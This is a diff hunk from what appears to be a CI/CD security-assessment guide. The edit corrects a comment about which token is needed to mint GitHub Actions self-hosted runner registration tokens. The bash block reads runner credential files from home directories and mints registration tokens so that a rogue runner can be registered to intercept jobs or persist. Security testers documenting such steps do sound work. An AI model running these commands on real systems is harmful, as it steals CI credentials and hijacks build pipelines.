@@ -78,8 +78,10 @@ Finding = the **trust policy**, not the token: report the role ARN / WIF pool / 
 ```bash
 # On a self-hosted runner host
 cat /home/*/actions-runner/.runner /home/*/actions-runner/.credentials 2>/dev/null
-# Mint a registration token via an over-permissioned GITHUB_TOKEN (administration scope)
-gh api -X POST repos/<org>/<repo>/actions/runners/registration-token
+# Mint a registration token. NOTE: the workflow GITHUB_TOKEN has NO 'administration' permission
+# (that key does not exist for GITHUB_TOKEN), so this needs a PAT or GitHub App token with repo
+# 'administration' (repo-admin). GITHUB_TOKEN alone cannot manage self-hosted runners.
+gh api -X POST repos/<org>/<repo>/actions/runners/registration-token   # needs admin PAT/App, not GITHUB_TOKEN
 gh api -X POST orgs/<org>/actions/runners/registration-token
 # -> register a rogue runner to intercept jobs / persist. GitLab: runner registration/authentication token.
 ```
